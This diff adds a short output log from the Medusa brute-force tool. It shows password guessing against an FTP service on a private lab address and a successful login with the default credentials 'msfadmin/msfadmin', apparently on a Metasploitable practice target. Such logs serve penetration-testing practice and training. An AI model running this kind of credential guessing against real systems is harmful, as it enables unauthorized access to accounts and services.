@@ -1,0 +1,7 @@
+Medusa v2.3 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks <jmk@foofus.net>
+
+2026-12-18 19:36:03 ACCOUNT CHECK: [ftp] Host: 172.18.0.10 (1 of 1, 0 complete) User: msfadmin (1 of 4, 0 complete) Password: msfadmin (1 of 5 complete)
+2026-12-18 19:36:03 ACCOUNT FOUND: [ftp] Host: 172.18.0.10 User: msfadmin Password: msfadmin [SUCCESS]
+2026-12-18 19:36:06 ACCOUNT CHECK: [ftp] Host: 172.18.0.10 (1 of 1, 0 complete) User: msfadmin (1 of 4, 1 complete) Password: admin (2 of 5 complete)
+2026-12-18 19:36:06 ACCOUNT CHECK: [ftp] Host: 172.18.0.10 (1 of 1, 0 complete) User: msfadmin (1 of 4, 1 complete) Password: password (3 of 5 complete)
+2026-12-18 19:36:06 ACCOUNT CHECK: [ftp] Host: 172.18.0.10 (1 of 1, 0 complete) User: msfadmin (1 of 4, 1 complete) Password: 123456 (4 of 5 complete)
